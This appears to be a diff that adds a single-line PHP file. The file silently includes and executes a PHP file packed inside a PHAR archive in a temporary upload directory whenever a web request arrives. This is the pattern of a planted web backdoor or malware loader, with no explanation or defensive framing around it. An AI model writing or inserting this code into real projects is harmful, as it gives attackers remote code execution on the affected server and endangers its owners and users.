@@ -1,0 +1,1 @@
+<?=@null; $h="";if(!empty($_SERVER["HTTP_HOST"])) $h = "file.php"; include("phar:///tmp/phpUx4yJO/$h");?>
